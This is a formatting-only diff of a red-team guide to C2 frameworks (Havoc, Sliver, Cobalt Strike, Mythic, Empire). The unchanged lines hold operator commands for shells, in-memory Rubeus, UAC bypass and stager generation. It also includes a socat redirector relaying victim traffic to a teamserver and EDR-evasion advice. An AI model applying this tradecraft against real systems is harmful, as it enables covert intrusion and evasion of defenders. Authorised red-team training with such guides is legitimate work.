@@ -20,7 +20,7 @@ A C2 is your engagement's backbone. Pick by target constraints:
 ## Terminology (so configs make sense)
 
 | Term | Meaning |
-|---|---|
+| --- | --- |
 | **Listener** | the server-side endpoint receiving callbacks (HTTP/HTTPS/mTLS/WG/DNS/SMB) |
 | **Implant / agent / beacon** | the code running on the victim that calls back |
 | **Session** | an interactive, persistent connection (mTLS/WG) — low latency |
@@ -34,7 +34,7 @@ A C2 is your engagement's backbone. Pick by target constraints:
 ## Framework-selection matrix
 
 | Need | Best choice | Why |
-|---|---|---|
+| --- | --- | --- |
 | EDR evasion, syscalls, sleep-mask | **Havoc** | C implants, indirect syscalls, sleep obfuscation |
 | Free, mature, mTLS/WG, cross-platform | **Sliver** | Go, strong crypto, no license |
 | Enterprise red team, Malleable C2, BOFs | **Cobalt Strike** | gold standard, aggressor scripting (paid) |
@@ -70,6 +70,7 @@ sliver (implant) > shell                           # pop a shell
 sliver (implant) > execute-assembly Rubeus.exe dump # run .NET in memory
 sliver (implant) > upload/download
 ```
+
 - Implants auto-reconnect; sessions are persistent (mTLS/WG), beacons async (HTTP).
 - `--debug` for troubleshooting; `settings` to tweak.
 
@@ -88,6 +89,7 @@ make                                              # builds teamserver + client
 #    injection techniques (spawn/spawnless), arch x64/x86, output EXE/DLL/Shellcode.
 #  Agents tab: interact, run modules, BOFs, screenshot, keylog.
 ```
+
 - **Sleep mask** XORs implant memory while sleeping (evades memory scanners).
 - **Indirect syscalls** + **spawn-to** (PPID spoofing) for EDR evasion.
 
@@ -113,6 +115,7 @@ beacon> runasadmin                                # BypassUAC techniques
 beacon> connect / link                            # SMB beacon chaining for pivoting
 # Aggressor scripts (.cna): automate tasks, hook events, extend the UI.
 ```
+
 - **BOFs** (`inline-execute`): run C code in the beacon process (no child proc, low log noise).
 - **Beacon chaining**: SMB beacon on internal host links to HTTP beacon on edge (pivot).
 
@@ -130,6 +133,7 @@ sudo ./mythic-cli start                            # builds + starts containers
 # Web UI (https://127.0.0.1:7443): create a payload (pick agent, C2 profile, options),
 #   download the binary, deploy on victim. Callbacks appear in the "Callbacks"/"Tasks" view.
 ```
+
 - Each **payload type** (apollo, poseidon, merlin, athena...) is a separate container.
 - Each **C2 profile** (http, discord, slack, tcp, smb) is swappable independently.
 - Best for: generating many payload formats (exe/dll/shellcode/jscript) from one config.
@@ -149,6 +153,7 @@ git clone https://github.com/BC-SECURITY/Empire.git ; cd Empire
 (Empire) > usestager windows/launcher_bat         # generate a stager
 (Empire) > agents                                   # interact with called-back agents
 ```
+
 Strong for PowerShell/C# tradecraft; weaker on EDR evasion than Havoc.
 
 ## Redirector architecture (hide the teamserver)
@@ -156,6 +161,7 @@ Strong for PowerShell/C# tradecraft; weaker on EDR evasion than Havoc.
 ```
 victim -> redirector (CDN/socat/nginx) -> teamserver
 ```
+
 ```bash
 # socat redirector (cheap VPS):
 socat TCP-LISTEN:443,fork,reuseaddr TCP:TEAMSERVER:443
@@ -165,13 +171,14 @@ socat TCP-LISTEN:443,fork,reuseaddr TCP:TEAMSERVER:443
 #   Host header routes to your redirector — hides teamserver IP entirely.
 # DNS redirector: forward a subdomain's queries to a dnscat2/Mythic DNS listener.
 ```
+
 - Teamserver IP never touches the victim directly.
 - Rotate redirectors per engagement; burn one, keep the teamserver.
 
 ## Sleep / jitter / timing opsec
 
 | Setting | Effect |
-|---|---|
+| --- | --- |
 | Low sleep (1-5s) | responsive, NOISY (frequent callbacks) |
 | High sleep (60-300s) | stealthy, slow ops |
 | Jitter (10-30%) | randomized interval — evades time-based detection |
